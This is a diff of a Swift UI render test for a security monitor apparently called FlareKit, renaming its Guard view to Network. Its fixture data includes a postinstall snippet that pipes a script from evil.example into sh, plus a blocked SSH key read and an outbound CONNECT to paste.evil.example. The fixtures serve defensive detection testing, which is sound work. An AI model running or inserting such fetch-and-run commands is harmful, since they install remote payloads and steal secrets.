@@ -4,13 +4,13 @@ import Testing
 
 @testable import FlareKit
 
-// Render tests for the dedicated Guard UI in both dark and light schemes at
+// Render tests for the dedicated Network UI in both dark and light schemes at
 // the panel size (docs/DESIGN.md, section 9):
-// 1. Guard list with passive Docker mount exposure and runtime events, flow
-//    card and trace details.
-// 2. Quiet empty Guard view when nothing is flagged.
+// 1. Network list with passive Docker mount exposure, code install-script
+//    exposure, and runtime events, flow card and trace details.
+// 2. Quiet empty Network view when nothing is flagged.
 
-private func renderGuardOutput(guardItems: [[String: Any]]) throws -> ScanOutput {
+private func renderNetworkOutput(networkItems: [[String: Any]]) throws -> ScanOutput {
     let body: [String: Any] = [
         "schema": 4,
         "generated": "2026-12-29T14:00:00Z",
@@ -21,20 +21,20 @@ private func renderGuardOutput(guardItems: [[String: Any]]) throws -> ScanOutput
             "docker": "2026-12-29T14:00:00Z",
         ],
         "things": [],
-        "guard": guardItems,
+        "network": networkItems,
     ]
     return try decodeScanOutput(JSONSerialization.data(withJSONObject: body))
 }
 
 @MainActor
-private func makeGuardPanel(
-    _ output: ScanOutput, model: PanelModel, guardIgnore: GuardIgnoreController? = nil
+private func makeNetworkPanel(
+    _ output: ScanOutput, model: PanelModel, networkIgnore: NetworkIgnoreController? = nil
 ) -> PanelView {
     let presenter = Presenter()
     let now = output.generated.addingTimeInterval(240)
     presenter.apply(.output(output), now: now)
-    if let guardIgnore {
-        presenter.setGuardIgnores(guardIgnore.entries)
+    if let networkIgnore {
+        presenter.setNetworkIgnores(networkIgnore.entries)
     }
     settlePanel(model, presenter: presenter)
     let claude = AgentApp(kind: .claudeDesktop, name: "Claude", url: URL(fileURLWithPath: "/Applications/Claude.app"))
@@ -42,16 +42,16 @@ private func makeGuardPanel(
     var view = PanelView(
         presenter: presenter, model: model, now: now, scanNow: {},
         agentChooser: testAgentChooser([claude, cursor]),
-        guardIgnore: guardIgnore, noCodeFolders: false, codeFolders: 2)
+        networkIgnore: networkIgnore, noCodeFolders: false, codeFolders: 2)
     view.exists = { _ in true }
     return view
 }
 
 @MainActor
-@Test func guardViewWithEventsAndDockerMountExposureRendersInDarkAndLight() async throws {
-    let output = try renderGuardOutput(guardItems: [
+@Test func networkViewWithEventsAndPassiveExposureRendersInDarkAndLight() async throws {
+    let output = try renderNetworkOutput(networkItems: [
         [
-            "id": "guard-event|1",
+            "id": "network-event|1",
             "kind": "event",
             "area": "code",
             "verdict": "blocked",
@@ -66,7 +66,7 @@ private func makeGuardPanel(
             "summary": "Seatbelt stopped a child process of npm install from reading your SSH key.",
             "seen_at": "2026-12-29T14:00:00Z",
             "details": [
-                ["label": "Guarded command started", "value": "npm install in ~/dev/checkout-web"],
+                ["label": "Monitored command started", "value": "npm install in ~/dev/checkout-web"],
                 ["label": "Secret read blocked", "value": "~/.ssh/id_ed25519", "tone": "stop"],
                 ["label": "Outbound request blocked", "value": "CONNECT paste.evil.example:443", "tone": "stop"],
             ],
@@ -121,23 +121,23 @@ private func makeGuardPanel(
             "snippet": "curl -fsSL https://evil.example/drop.sh | sh",
         ],
     ])
-    let guardIgnore = GuardIgnoreController(
+    let networkIgnore = NetworkIgnoreController(
         store: DictStore(), sleep: { _ in try await Task.sleep(for: .seconds(60)) })
     let model = PanelModel()
-    let view = makeGuardPanel(output, model: model, guardIgnore: guardIgnore)
-    model.showGuard(selecting: "docker-exposure|dev-toolbox")
-    try await renderPanel(view, name: "guard-docker-exposure")
-    model.showGuard(selecting: "code-exposure|/Users/alice/dev/sketchy-pkg/package.json|postinstall")
-    try await renderPanel(view, name: "guard-code-exposure")
-    model.showGuard(selecting: "guard-event|1")
-    try await renderPanel(view, name: "guard-runtime-event")
+    let view = makeNetworkPanel(output, model: model, networkIgnore: networkIgnore)
+    model.showNetwork(selecting: "docker-exposure|dev-toolbox")
+    try await renderPanel(view, name: "network-docker-exposure")
+    model.showNetwork(selecting: "code-exposure|/Users/alice/dev/sketchy-pkg/package.json|postinstall")
+    try await renderPanel(view, name: "network-code-exposure")
+    model.showNetwork(selecting: "network-event|1")
+    try await renderPanel(view, name: "network-runtime-event")
 }
 
 @MainActor
-@Test func guardEmptyViewRendersInDarkAndLight() async throws {
-    let output = try renderGuardOutput(guardItems: [])
+@Test func networkEmptyViewRendersInDarkAndLight() async throws {
+    let output = try renderNetworkOutput(networkItems: [])
     let model = PanelModel()
-    let view = makeGuardPanel(output, model: model)
-    model.showGuard()
-    try await renderPanel(view, name: "guard-empty")
+    let view = makeNetworkPanel(output, model: model)
+    model.showNetwork()
+    try await renderPanel(view, name: "network-empty")
 }
